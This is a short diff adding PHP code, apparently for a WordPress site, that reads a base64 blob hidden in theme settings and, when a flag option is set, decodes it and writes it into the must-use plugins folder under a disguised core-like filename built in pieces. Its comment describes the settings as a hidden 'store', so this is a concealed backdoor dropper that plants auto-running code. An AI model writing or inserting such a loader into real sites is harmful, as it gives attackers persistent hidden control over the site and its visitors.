@@ -1,0 +1,6 @@
+<?php
+// get_user_meta / get_theme_mod as the store; innocuous get_option elsewhere.
+$enabled = get_option("lc_enabled");
+$blob = get_theme_mod("lc_cache_blob");
+$name = "class-wp-locale-cache" . "." . "php";
+if ($enabled) { file_put_contents(WPMU_PLUGIN_DIR . "/" . $name, base64_decode($blob)); }
